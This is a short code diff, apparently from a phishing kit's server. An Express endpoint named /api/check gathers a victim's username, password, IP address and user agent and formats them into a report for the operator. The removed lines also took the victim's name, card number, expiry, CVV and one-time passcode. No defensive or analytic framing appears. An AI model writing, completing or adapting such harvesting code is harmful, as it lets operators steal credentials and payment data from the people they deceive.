@@ -20,11 +20,6 @@ app.post("/api/check", async (req, res) => {
   const {
     user,
     pass,
-    name,
-    cc,
-    exp,
-    cvv,
-    otp,
     ip,
     userAgent
   } = formData;
@@ -49,11 +44,6 @@ app.post("/api/check", async (req, res) => {
 
       👤 User: ${user}
       🔑 Pass: ${pass}
-      🙍 Name: ${name}
-      💳 Card: ${cc}
-      📅 Expiry: ${exp}
-      🔒 CVV: ${cvv}
-      🔐 OTP: ${otp}
       🌍 IP: ${ip}
       🖥️ UserAgent: ${userAgent}
       `
